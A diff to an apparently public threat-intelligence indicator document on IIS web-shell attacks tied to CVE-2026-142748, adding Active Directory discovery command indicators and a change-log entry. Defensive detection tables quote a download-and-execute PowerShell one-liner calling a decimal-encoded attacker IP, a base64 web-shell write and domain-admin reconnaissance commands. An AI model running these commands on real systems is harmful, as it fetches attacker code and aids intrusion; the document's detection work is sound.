@@ -4,7 +4,7 @@
 |---|---|
 | Author | Christoph Gruber |
 | First published | 10 December 2026 |
-| Last updated | 11 December 2026, 21:24 UTC |
+| Last updated | 11 December 2026, 23:24 UTC |
 | Status | Living document, consolidated from public vendor reporting and reviewed hourly by an automated task; see the change log in section 12 |
 | Classification | TLP:CLEAR (all content derived from public sources) |
 | Licence | Apache License 2.0 |
@@ -101,6 +101,7 @@ IIS logs spaces as `+`. Preserve the raw request next to any decoded form, and i
 | User agents `nemesiis-cve-2026-142748-poc`, `Nemesiis-Auditor/1.0`, `Mozilla/5.0 (NemesIIS)` | Tooling fingerprints; trivially spoofable | [P], [TS] |
 | User agent `Mozilla/5.0 (compatible; exposure-check)` with requests for `WebResource.axd`, `trace.axd` | Reconnaissance scanner, no injection | [TS] |
 | Request header `X-Correlation-ID` on POST requests; response header `X-Cache` with `MISS`, `BYPASS` or `HIT` on a fake IIS 404 page | Key check and decoy behaviour of the `default_jsbg.ashx` web shell | [FE] |
+| Section labels `~~D~~`, `~~DNS~~`, `~~W~~`, `~~DA~~`, `~~U~~`, `~~C~~`, `~~END~~`; also `@@` markers ending in `:B@@` or `:E@@` | Output labels in command lines of the Active Directory discovery variant; not seen in normal administration | [FE] |
 
 ## 5. Host Indicators
 
@@ -144,6 +145,7 @@ IIS logs spaces as `+`. Preserve the raw request next to any decoded form, and i
 | `powershell.exe -NoProfile -NonInteractive -Command [IO.File]::WriteAllBytes(...)` with `[Convert]::FromBase64String`, target under `C:\inetpub\wwwroot` | Web shell write in a single command, seen with `default_jsbg.ashx` | [FE] |
 | `cmd.exe /c start /b powershell -c "iWR -USEb hxxp://3024601841:1999/c\|ieX"` | Detached script download with abbreviated aliases; `3024601841` is the decimal form of 180.71.194[.]241, so also search command lines for decimal, hex and octal IP forms | [FE] |
 | `WmiPrvSE.exe` starting `notepad++.exe` from `C:\ProgramData` or `C:\Windows\Temp` | Backdoor sideloaded into a signed portable Notepad++ and launched through WMI, outside the `w3wp.exe` tree; reported by other researchers | [FE] |
+| Single `cmd.exe` command under `w3wp.exe` running `hostname`, reading `%USERDOMAIN%` and `%USERDNSDOMAIN%`, `whoami`, `whoami /groups` filtered for Domain Admins with `findstr`, `net user /domain` and `net group "Domain Computers" /domain`; output to `%TEMP%\o`, errors to `%TEMP%\e`, closed with `NEMESIIS-END` | Automated Active Directory discovery that checks whether the pool identity is a domain admin; may precede lateral movement | [FE] |
 
 ### 5.2 Files and paths
 
@@ -438,6 +440,7 @@ Newest entry first. Times in UTC.
 
 | Date and time | Change |
 |---|---|
+| 2026-12-11 23:24 | Added Active Directory discovery command line and ~~D~~ to ~~END~~ output section labels from Field Effect update 9 [FE] |
 | 2026-12-11 21:24 | Added Sophos Weaxor ransomware telemetry (22 servers, 21 organisations from 9 December) to the timeline [SO] |
 | 2026-12-11 18:24 | Added ThreatLocker detect policies TL.NC.1962 and TL.AAL.1963 and ringfencing controls to the rules table; new source [TL] |
 | 2026-12-11 18:14 | Added default_jsbg.ashx web shell, hash, headers, decimal-IP download, Notepad++ sideloading and npp tasks [FE]; beacon URIs [BD], [R7]; timeline [TD], [H]; Rapid7 IP correction; CVE-2026-105519 KBs [Q]; Sophos IPS, Elastic, Symantec, Blackpoint rules; new source [EL] |
